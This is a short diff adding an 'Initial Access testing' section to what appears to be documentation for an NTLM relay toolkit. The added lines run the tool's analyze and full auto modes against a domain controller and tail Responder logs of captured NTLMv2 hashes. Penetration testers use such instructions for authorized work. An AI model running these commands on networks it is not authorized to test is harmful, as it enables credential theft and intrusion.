@@ -3,6 +3,18 @@ MANUAL: https://github.com/nullenc0de/relaytoolkit
 Tools:
 * toolkit
 
+Attack - Initial Access testing:
+```bash
+#Start with analyze mode to identify opportunities:
+sudo python3 toolkit.py --auto --analyze -i eth0
+#Run full auto sequence when ready:
+sudo python3 toolkit.py --auto -i eth0 -dc 192.168.1.10 -d corp.local
+#Monitor captured hashes in Responder logs:
+tail -f /usr/share/responder/logs/SMB-NTLMv2-SSP-192.168.1.10.txt
+```
+
+
+Commands:
 Auto mode
 ```bash
 # Full automatic testing
